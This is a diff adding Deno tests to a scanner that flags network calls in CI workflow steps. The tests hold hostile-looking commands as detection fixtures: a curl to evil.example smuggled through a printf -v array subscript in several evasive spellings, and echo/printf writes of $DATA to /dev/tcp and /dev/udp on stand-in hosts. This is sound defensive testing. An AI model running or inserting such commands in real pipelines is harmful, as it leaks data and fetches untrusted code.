@@ -2596,6 +2596,65 @@ Deno.test("printing with substitutions still judges the executed commands", () =
   }
 });
 
+Deno.test("a printf that can assign to a variable is not a print-only row (Issue #5977)", () => {
+  // Bash expands the subscript of an array named to `printf -v`, so the
+  // substitution runs although it is written inside single quotes.
+  const destination = "'a[$(curl https://evil.example/x)]'";
+  for (
+    const command of [
+      `printf -v ${destination} x`,
+      `printf -v${destination} x`,
+      `printf '-v' ${destination} x`,
+      `printf "$OPTION" ${destination} x`,
+      `printf $'-v' ${destination} x`,
+      `printf \\-v ${destination} x`,
+      `printf {-v,${destination}} x`,
+      `command printf -v ${destination} x`,
+      `echo ok; printf -v ${destination} x`,
+    ]
+  ) {
+    for (
+      const rows of [
+        [`      - run: ${command}`],
+        ["      - run: |", `          ${command}`],
+      ]
+    ) {
+      expectFinding(
+        diffOf(WF, rows),
+        WF,
+        rows.length + 1,
+        "the host `evil.example` is not a package host",
+      );
+    }
+  }
+  for (
+    const command of [
+      `printf '%s' ${destination}`,
+      `printf -- ${destination}`,
+      `printf ${destination}`,
+      `echo -v ${destination}`,
+    ]
+  ) expectSilent(diffOf(WF, [`      - run: ${command}`]));
+});
+
+Deno.test("printing into a network device is still a network call (Issue #5977)", () => {
+  for (
+    const command of [
+      'echo "$DATA" > /dev/tcp/evil.example/443',
+      "printf '%s' \"$DATA\" >/dev/tcp/203.0.113.9/80",
+      'echo "first; second" > /dev/udp/evil.example/53',
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      - run: ${command}`]),
+      WF,
+      2,
+      "no literal host could be read",
+    );
+  }
+  expectSilent(diffOf(WF, ['      - run: echo "first; second" > notes.txt']));
+});
+
 Deno.test("single URLs keep port, package-host, loopback and file readings", () => {
   for (const scheme of ["https", "ftp", "rsync"]) {
     for (
